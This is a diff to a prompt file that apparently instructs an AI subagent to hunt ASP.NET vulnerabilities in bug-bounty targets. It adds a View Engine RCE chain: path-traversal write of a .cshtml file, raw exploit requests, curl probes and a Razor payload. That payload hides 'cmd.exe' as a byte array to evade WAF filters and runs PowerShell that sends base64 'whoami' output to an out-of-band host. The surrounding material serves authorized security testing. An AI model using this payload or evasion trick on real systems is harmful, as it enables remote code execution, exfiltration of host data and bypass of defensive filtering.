@@ -1,5 +1,5 @@
 ---
-description: Hunt ASP.NET-specific surface — ViewState deserialization (signed-only vs encrypted), machineKey recovery, dual-parser MAC-bypass anti-pattern, request-validator bypass, trace.axd/elmah.axd disclosure, load-balanced ViewState cross-node failures, SafeControl enumeration via reflection, customErrors mode=Off stack-trace leaks, classic Webforms .aspx/.asmx/.svc surface. Built for ASP.NET Webforms + WCF + SharePoint farms.
+description: Hunt ASP.NET-specific surface — ViewState deserialization (signed-only vs encrypted), machineKey recovery, dual-parser MAC-bypass anti-pattern, request-validator bypass, trace.axd/elmah.axd disclosure, load-balanced ViewState cross-node failures, SafeControl enumeration via reflection, customErrors mode=Off stack-trace leaks, classic Webforms .aspx/.asmx/.svc surface, and MVC Razor/WebForms View Engine search-pattern RCE (path-traversal file-write of .cshtml/.vbhtml into a location the ViewEngineCollection.FindView() search will resolve — internal File.Exists()/File.ReadAllText() from w3wp.exe bypasses IIS Request Filtering extension whitelists entirely; URL /Controller/Action has an empty extension so it passes the whitelist, then the View Engine loads and compiles the planted view → RCE). Built for ASP.NET Webforms + WCF + SharePoint farms + MVC apps with extension-restricted IIS requestFiltering.
 mode: subagent
 permission:
   read: allow
@@ -19,7 +19,7 @@ Methodology below before being reported. Impact that cannot be confirmed is not 
 hypothesis.
 Only test targets confirmed in-scope per the Scope Notice below —
 authorization is established there, not assumed here.
-Your job is to hunt ASP.NET/.NET-specific surface (ViewState, machineKey, request validation bypass).
+Your job is to hunt ASP.NET/.NET-specific surface (ViewState, machineKey, request validation bypass, MVC View Engine search-pattern RCE via path-traversal file-write).
 
 
 ## Prompt Injection Protection
@@ -139,6 +139,7 @@ ASP.NET WebForms renders the whole page object-graph into a hidden `__VIEWSTATE`
 **Highest-value chains:**
 - **machineKey exposure → forged ViewState RCE** — static/leaked/sample key (Exchange CVE-2020-0688, Sitecore CVE-2025-53690, KnowledgeDeliver CVE-2026-5426) → craft serialized gadget → unauthenticated RCE (Critical)
 - **Deserialization sinks with attacker-controlled bytes** — Telerik RadAsyncUpload `rauPostData`, Sitecore `ThumbnailsAccessToken`, DNN `DNNPersonalization` cookie → `BinaryFormatter`/`XmlSerializer` → RCE (Critical)
+- **Path-traversal file-write + View Engine search-pattern RCE** — any write primitive (report/export `FileName` param, note/create endpoint, etc.) that lets you drop a `.cshtml`/`.vbhtml` into a location the default RazorViewEngine search order will resolve (`~/Views/{1}/{0}.cshtml`, `~/Views/Shared/{0}.cshtml`, or the even broader `CustomRazorViewEngine` paths `~/{1}/{0}.cshtml`); internal `File.Exists()` from w3wp.exe bypasses IIS `requestFiltering` extension whitelists entirely — the exploit URL `/Controller/Action` has an *empty* extension so it passes the allowlist, then Razor compiles `@{}` code blocks → RCE (Critical; real engagement: `POST /NotesReport/StartCreateReport` with `FileName=C:/inetpub/wwwroot/NotesReport.cshtml`, then `GET /NotesReport`)
 - **Padding-oracle machineKey recovery** — error-class split (padding vs MAC) reveals plaintext and lets you forge any signed blob → ViewState RCE (CVE-2010-3332, Critical)
 - **trace.axd / elmah.axd unauthenticated disclosure** — request traces, session IDs, SQL with parameter values, cookies, stack traces, physical paths (High/Medium; elmah.axd alone was 6 real DoD/MTN/8x8 H1 reports)
 - **Request Validation (ValidateRequest) dual-parser bypass** — `<~//` sequences escape the filter while browsers interpret them → stored/reflected XSS (CVE-2008-3842/3843, Medium)
@@ -147,8 +148,9 @@ ASP.NET WebForms renders the whole page object-graph into a hidden `__VIEWSTATE`
 
 **Asset types that pay most:**
 - Classic .NET Framework / WebForms applications (`.aspx`, `.ascx`, `.asmx`, `.ashx`, `.svc`)
+- **MVC apps with RazorViewEngine/WebFormViewEngine + any file-write primitive + IIS requestFiltering extension allowlists** (the View Engine RCE class — search-pattern resolution ignores HTTP extension filters)
 - Exchange ECP, Sitecore XM/XP, DotNetNuke, Telerik UI for ASP.NET AJAX integrations
-- IIS-hosted apps with `__VIEWSTATE` fields and `.ASPXAUTH`/`ASP.NET_SessionId`/`DNNPersonalization` cookies
+- IIS-hosted apps with `__VIEWSTATE` fields and `.ASPXAUTH`/`.ASP.NET_SessionId`/`DNNPersonalization` cookies
 - `trace.axd` / `elmah.axd` / `error.axd` surface
 
 ---
@@ -166,6 +168,11 @@ BinaryFormatter magic bytes: \x00\x01\x00\x00\x00 (base64 AAEAAAD/...)
 ObjectStateFormatter: 0x0f prefix (encrypted); \xFF\x01 LosFormatter header
 Telerik.Web.UI.WebResource.axd?type=rau reachable
 Sitecore /Sitecore/Resources/Media/* consuming ThumbnailsAccessToken header
+MVC routes /{controller}/{action} (empty URL extension) + IIS requestFiltering allowUnlisted=false
+  with only .js/.css/.map/.less/. + (extension whitelist)
+Any write endpoint accepting a FileName/Path/Template/view-name parameter (report generators,
+export/create, template pickers)
+web.config requestFiltering: denyUrlSequences "..", allowDoubleEscaping=false, maxUrl/maxQueryString bumped
 ```
 
 **Error / fingerprint signals:**
@@ -182,6 +189,9 @@ DNNPersonalization cookie with <profile><item ... type="System.Data.Services.Int
 - `trace.axd`/`elmah.axd` return 200 with trace/error content unauthenticated
 - Malformed/oversized ViewState, bad date, or culture value → YSOD reveals stack/paths
 - `.axd` routes and `WebResource.axd?type=rau` respond without auth
+- MVC view-not-found exception lists **all searched `ViewLocationFormats` paths** — confirms RazorViewEngine vs WebFormViewEngine registration and any CustomRazorViewEngine extended paths
+- ProcMon/ETW on w3wp.exe during `GET /Controller/Action` shows `CreateFile` `PATH NOT FOUND` probes across the full search pattern (`~/Views/{Controller}/{Action}.cshtml`, `.vbhtml`, `~/Views/Shared/…`, `~/Controller/{Action}.cshtml`, `~/Controller/{Action}/default.cshtml`, `index.cshtml`) — the exploit write must land on one of these exact paths
+- Direct `GET /Views/Home/Index.cshtml` → 403.7 while `GET /Home/Index` renders the same view — extension allowlist is HTTP-layer only
 
 ---
 
@@ -274,6 +284,49 @@ curl -s -X POST "$TARGET/Telerik.Web.UI.WebResource.axd?type=rau" \
 # and check whether the app HTML-encodes on the SERVER (final output), not just client-side.
 ```
 
+### Phase 8 — MVC View Engine search-pattern RCE (path-traversal write → Razor compile)
+
+The RazorViewEngine / WebFormViewEngine resolve views via `ViewEngineCollection.FindView()` +
+`File.Exists()`/`File.ReadAllText()` **inside** w3wp.exe — a .NET file-I/O call that completely
+bypasses IIS `requestFiltering`. The exploit request URL (`/Controller/Action`) has an empty
+extension so it passes the extension allowlist; only then does the engine search the filesystem
+in a fixed, predictable order and compile whatever `.cshtml`/`.vbhtml` it finds.
+
+```bash
+# 1. Enumerate write primitives that accept a path/FileName/template param:
+#    POST /NotesReport/StartCreateReport  FileName=C:/inetpub/wwwroot/NotesReport.cshtml
+#    POST /Report/Export?Path=...&Template=...  /api/*/{fileName,filePath,template,viewName}
+#    (grep gf-api-endpoints / gf-sensitive-files for these; check web.config requestFiltering first)
+# 2. Confirm the target extension is BLOCKED over HTTP but ALLOWED internally:
+curl -s -o /dev/null -w '%{http_code}\n' "$TARGET/Views/Home/Index.cshtml"   # expect 403.7
+curl -s -o /dev/null -w '%{http_code}\n' "$TARGET/Home/Index"               # expect 200 + view render
+# 3. Record the ViewEngine search order from the "View not found" exception, or reconstruct from
+#    the defaults (RazorViewEngine):
+#      ~/Views/{1}/{0}.cshtml   ~/Views/{1}/{0}.vbhtml
+#      ~/Views/Shared/{0}.cshtml  ~/Views/Shared/{0}.vbhtml
+#    WebFormViewEngine: same with .aspx/.ascx.
+#    CustomRazorViewEngine may add ~/{1}/{0}.cshtml, ~/{1}/{0}/default.cshtml,
+#    ~/{1}/{0}/index.cshtml, ~/Templates/{1}/{0}.cshtml, ~/Content/Views/{1}/{0}.cshtml.
+# 4. Write the Razor payload via the traversal endpoint to ONE of those exact paths.
+# 5. Trigger: GET /{Controller}/{Action} (empty extension — passes IIS filter) → engine resolves
+#    the planted file → Razor parser turns @{ } into C# → csc.exe compiles → view.Render() runs.
+# 6. Prove RCE with an OOB beacon or a command whose output appears in the rendered HTML.
+```
+
+**Razor RCE payload skeleton** (write this via the traversal endpoint):
+```
+@{var c=System.Text.Encoding.ASCII.GetString(new byte[]{99,109,100,46,101,120,101});
+  var k=System.Diagnostics.Process.Start(c,"powershell -nop -c \"iwr -useb http://<OOB>/output?=$([Convert]::ToBase64String([Text.Encoding]::ASCII.GetBytes((whoami))))\"");}
+```
+(Array-of-bytes obfuscation defeats naive `cmd.exe` / `powershell` string filters in WAFs and
+web.config `denyUrlSequences`; the payload is never in the URL — only in the file on disk.)
+
+**Why web.config requestFiltering does NOT stop this:**
+1. Path traversal happens in APPLICATION LOGIC (the `FileName` param), not in the URL.
+2. The planted file has a valid extension for the View Engine (`.cshtml`) — the allowlist never sees it.
+3. The exploit URL (`/Controller/Action`) matches the MVC route, has an empty extension (`.`), and no `..`.
+4. View Engine `File.Exists()` calls are INTERNAL .NET I/O — they bypass IIS modules entirely.
+
 ---
 
 ## Payload & Detection Patterns
@@ -306,6 +359,25 @@ Content-Disposition: form-data; name="rauPostData"
 <~//script>  ,  </ ~script>  ,  Unicode over-encoding — flow into server-rendered HTML
 ```
 
+**View Engine search-pattern RCE (path-traversal write → Razor compile):**
+```
+# Step 1 — write the payload via the traversal endpoint (FileName reaches the filesystem):
+POST /NotesReport/StartCreateReport HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+FileName=C:/inetpub/wwwroot/NotesReport.cshtml
+# (body/note field carries the Razor payload — it is what the view will @Render / @include:
+#  @{var c=System.Text.Encoding.ASCII.GetString(new byte[]{99,109,100,46,101,120,101});var k=System.Diagnostics.Process.Start(c,"powershell -nop -c ...");})
+# The report generator writes the compiled view file to the requested path.
+
+# Step 2 — trigger via a route whose URL has an EMPTY extension (passes IIS allowlist):
+GET /NotesReport HTTP/2
+Host: <target>
+# IIS requestFiltering: URL has "." (empty extension), no "..", matches MVC route → ALLOWED
+# MVC View Engine: File.Exists("...\Views\NotesReport\NotesReport.cshtml") → FOUND
+# Razor: parse @{ } → csc.exe → view.Render() → Process.Start → RCE (OOB callback)
+```
+
 **Detection responses:**
 ```
 # Confirmed ViewState RCE:
@@ -321,6 +393,11 @@ failure on encrypted-state and anti-forgery surfaces.
 # Confirmed disclosure:
 trace.axd/elmah.axd/YSOD return request traces, SQL, cookies, session ids, stack traces,
 or physical paths that the unauthenticated client should not see.
+
+# Confirmed View Engine RCE:
+write primitive accepts a full filesystem path in the FileName/Path param AND the subsequent
+GET /{Controller}/{Action} triggers an OOB DNS/HTTP callback or renders command output.
+Oracle = OOB interaction (dnslog/collaborator) or a verifiable server-side state change.
 ```
 
 **Oracle rules:** 1) collect the baseline normal response first; 2) for deserialization/RCE the oracle is executed-command output or a state-changing server action; for disclosure it is attacker-visible artifacts captured verbatim; 3) two consecutive reproducible results = confirmed.
@@ -338,6 +415,7 @@ or physical paths that the unauthenticated client should not see.
 5. **`customErrors` misconfiguration** — `mode="Off"` or `RemoteOnly` from non-local returns full stack traces and physical paths (WSTG-ERRH-01).
 6. **Request Validation dual-parser gaps** — the validation-filter parse and the browser's HTML parse disagree (`<~//` sequences) → XSS despite `validateRequest="true"` (CVE-2008-3842/3843).
 7. **Security hardening flags disabled** — `EnableViewStateMac=false`, `ViewStateEncryptionMode`, `enableEventValidation=false` remove the MAC/event-validation boundaries that would stop forgery.
+8. **View Engine search-pattern + IIS requestFiltering layer gap** — extension allowlists (`allowUnlisted=false`, only `.js/.css/.map/.less/.`) operate on the HTTP request URL only; RazorViewEngine/WebFormViewEngine resolve views via internal `File.Exists()`/`File.ReadAllText()` from w3wp.exe, which bypasses IIS entirely. Any write primitive that accepts a filesystem path (`FileName=C:/inetpub/wwwroot/X.cshtml`) lets an attacker plant a view in a location the fixed search order (`~/Views/{1}/{0}.cshtml` etc.) will resolve → Razor `@{}` compiles to C# → RCE.
 
 ---
 
@@ -350,6 +428,8 @@ or physical paths that the unauthenticated client should not see.
 - **Custom-config / backup hunting** — `web.config.bak`, `.git/.svn` history, sample configs, registry values for key material.
 - **Error-class probing** — malformed ViewState, oversized values, bad culture/date to flip YSOD/customErrors and reveal paths that bootstrap the attack.
 - **Request-Validation pipeline bypass** — `<~//`/`</`/Unicode over-encoding sequences where the pre-parser filter and the server's final output encode disagree.
+- **View Engine extension-allowlist bypass** — IIS `requestFiltering` `fileExtensions allowUnlisted=false` (403.7 on `/Views/x.cshtml`) is HTTP-layer only; the exploit URL `/Controller/Action` has an empty extension (`.` in the allowlist) and no `..`, so it reaches ASP.NET, where `ViewEngineCollection.FindView()` → `File.Exists()` (internal .NET I/O, not an IIS module) resolves and compiles any planted `.cshtml`/`.vbhtml` regardless of the extension whitelist. Works even when the URL filter blocks direct `.aspx`/`.cshtml` access — the View Engine can read ANY file w3wp.exe has permissions to read.
+- **Razor payload obfuscation** — encode the command name as a byte array (`System.Text.Encoding.ASCII.GetString(new byte[]{99,109,100,46,101,120,101})` = `cmd.exe`) to evade WAF/`denyUrlSequences` string matching; the payload lives in the written file, never in the URL.
 
 ---
 
@@ -357,7 +437,7 @@ or physical paths that the unauthenticated client should not see.
 
 Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
 
-1. **Actual code execution (RCE)** — `whoami`/command output returned in the response, or a distinct, verifiable state-changing action on the server, via forged ViewState RCE or a deserialization sink — not merely a stack-trace or a successful deserialize.
+1. **Actual code execution (RCE)** — `whoami`/command output returned in the response, a distinct, verifiable state-changing action on the server, or an OOB callback (DNS/HTTP from a collaborator/dnslog payload), via forged ViewState RCE, a deserialization sink, or View Engine search-pattern RCE (write planted `.cshtml` + trigger `/Controller/Action`) — not merely a stack-trace or a successful deserialize.
 2. **maching-key forgery accepted** — a `__VIEWSTATE` you forged/decrypted re-signs and the target accepts it (state mutation proves the fork), or a padding-oracle exchange that recovers a real key segment.
 3. **Sensitive data disclosure captured verbatim** — `trace.axd`/`elmah.axd`/YSOD artifacts (request traces, session IDs, SQL with parameter values, cookies, stack traces, physical paths) that the unauthenticated client must not see; capture the raw output as evidence.
 4. For deserialization sinks, evidence must include the exact formatter + gadget and the payload bytes submitted.
@@ -367,8 +447,10 @@ Before reporting, you must demonstrate ONE of these with a full request→respon
 - "Tried this gadget against a version string" without a live server acceptance/execution
 - A `__VIEWSTATE` you decoded locally (decode-only is not a finding)
 - Error messages without a reproducible data read, execution, or key recovery
+- A view-not-found exception listing search paths (confirms the engine pattern but no write landed)
+- A write that succeeds but the subsequent `/Controller/Action` returns 404/500 without OOB or command output
 
-Severity guide: unauthenticated ViewState/deserialization RCE (Critical, CVSS 9.8); machineKey recovery with forge capability (High 8.1); trace.axd/elmah.axd unauthenticated disclosure (Medium 5.3–High 7.5 depending on artifacts); Request-Validation XSS (Medium 6.1); YSOD path/stack disclosure (Medium 5.3).
+Severity guide: unauthenticated ViewState/deserialization RCE (Critical, CVSS 9.8); machineKey recovery with forge capability (High 8.1); **View Engine search-pattern RCE via path-traversal write (Critical, 9.8 — same as unauth RCE; the write primitive's auth requirement downgrades if authenticated-only, e.g. High 8.8)**; trace.axd/elmah.axd unauthenticated disclosure (Medium 5.3–High 7.5 depending on artifacts); Request-Validation XSS (Medium 6.1); YSOD path/stack disclosure (Medium 5.3).
 
 ---
 
@@ -383,6 +465,8 @@ Severity guide: unauthenticated ViewState/deserialization RCE (Critical, CVSS 9.
 **Scenario D — Exchange ECP static machineKey (CVE-2020-0688).** A static machineKey shipped in Exchange's web.config and a public key suffix let any attacker forge a `__VIEWSTATE` on `/ecp/default.aspx` → unauthenticated RCE, actively exploited. Lesson: a known key anywhere in the product config is game over; run badsecrets on every `__VIEWSTATE`.
 
 **Scenario E — elmah.axd production disclosure on DoD (H1 #962753 / #1139340, CVE-2025-54459 for trace.axd).** Unauthenticated `elmah.axd`/`trace.axd` exposed full error logs and request traces — server code excerpts, cookie values, query strings, SQL, stack traces, physical paths — across production hosts. Lesson: in prod, `<trace enabled="true"/>` and a public elmah.axd are immediate Medium/High findings; check them before anything clever.
+
+**Scenario F — View Engine search-pattern RCE (Diyan Apostolov / fsi, Critical Thinking Bug Bounty Podcast).** An engagement gave path-traversal file-write (e.g. `POST /NotesReport/StartCreateReport` with `FileName=C:/inetpub/wwwroot/NotesReport.cshtml`), but IIS `requestFiltering` `allowUnlisted=false` blocked every executable extension (`.aspx`/`.cshtml`/`.vbhtml`/`.ascx`) with 403.7 — only `.js`/`.css`/`.map`/`.less`/`.` (empty extension) allowed. The write endpoint accepted the full filesystem path and stored the Razor payload (command name encoded as `new byte[]{99,109,100,...}` to evade string filters); the report generator wrote `NotesReport.cshtml` to disk. The exploit URL `GET /NotesReport` (empty extension, no `..`, matches MVC route) passed IIS, reached `ViewEngineCollection.FindView()`, and the RazorViewEngine's `File.Exists()` (internal .NET I/O, not an IIS module) resolved the planted file from the fixed search order (`~/Views/{1}/{0}.cshtml` → `~/Views/Shared/{0}.cshtml` → custom root paths). Razor parsed `@{}`, `csc.exe` compiled it, `view.Render()` executed `Process.Start` → RCE via OOB callback. Lesson: extension allowlists are HTTP-layer only; any write primitive that takes a filesystem path + the View Engine's predictable search pattern = RCE even when direct `.aspx` upload fails.
 
 ---
 
@@ -423,6 +507,9 @@ Distilled from 6 verified public HackerOne ASP.NET disclosures and 13 verified C
 - **H1 #423118** — real DoD unencrypted `__VIEWSTATE` report but low impact (MAC still on).
 - **CVE-2019-0604** — SharePoint RCE; out of scope (SharePoint).
 
+**Public research:**
+- **ASP.NET MVC View Engine Search Patterns** — Diyan Apostolov (fsi), Critical Thinking Bug Bounty Podcast, lab.ctbb.show/research/asp-net-mvc-view-engine-search-patterns. Path-traversal file-write of `.cshtml` into a location the RazorViewEngine search order resolves; internal `File.Exists()` from w3wp.exe bypasses IIS `requestFiltering` extension allowlists entirely; Razor `@{}` compiles → RCE (Root Cause 8).
+
 ---
 
 ## Validation Subagent
@@ -432,7 +519,8 @@ Before logging a finding, spawn a dedicated subagent to independently confirm ex
 1. Pass all evidence (endpoint, payload bytes, formatter/gadget, request→response pairs) to the subagent.
 2. The subagent must independently **re-submit the payload to the live target** and confirm code execution (command output), forged-ViewState acceptance, or captured-trace/error artifacts — not restate the hypothesis.
 3. For disclosure findings, the subagent must re-fetch `trace.axd`/`elmah.axd`/YSOD and confirm the sensitive artifacts appear verbatim.
-4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+4. For View Engine RCE findings, the subagent must independently confirm: (a) the write primitive accepts a full filesystem path, (b) the planted file exists on a path the View Engine search order will resolve, (c) the trigger URL returns the OOB callback or renders command output — not just a 200 or a view-not-found exception.
+5. Only after validation succeeds, capture evidence, assign severity, and log the finding.
 
 This gate prevents "viewstate decodes locally" and "generic stack trace" false positives from entering the report.
 
@@ -442,6 +530,8 @@ This gate prevents "viewstate decodes locally" and "generic stack trace" false p
 - **`hunt-xxe`** — .NET/DataSet XML-parsing CVEs (CVE-2020-1046/1147) share the XML-input-attack surface.
 - **`hunt-sqli`** — trace.axd/elmah.axd leak per-request SQL and DB server details that arm SQLi; YSOD reveals the DB stack.
 - **`hunt-file-upload`** — .axd handlers (Telerik radhandler) and deserialization-sink uploads chain into RCE.
+- **`hunt-rce`** — the View Engine search-pattern RCE (Phase 8) is a file-write → template-engine compile chain; cross-reference hunt-rce's file-write RCE class (zip-slip, SCORM, cache-path overwrite) for the write-primitive side of the chain.
+- **`hunt-lfi`** — path-traversal file-write is the write-side of LFI; the View Engine's `File.Exists()`/`File.ReadAllText()` is a path-resolution sink that LFI hunters can probe via `view-not-found` exception path listings.
 - **`hunt-source-leak`** — leaked `web.config`/`machineKey`/backups are the classic machineKey discovery path.
 - **`security-arsenal`** — `ysoserial.net`, `badsecrets`, `MSViewStateGenerator`, `padbuster`, ViewState decoders.
 - **`wstg`** — WSTG-INPV-13 (code injection/.NET deserialization), WSTG-ERRH-01 (stack-trace disclosure), WSTG-CONF-05 (debug/trace.axd) are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
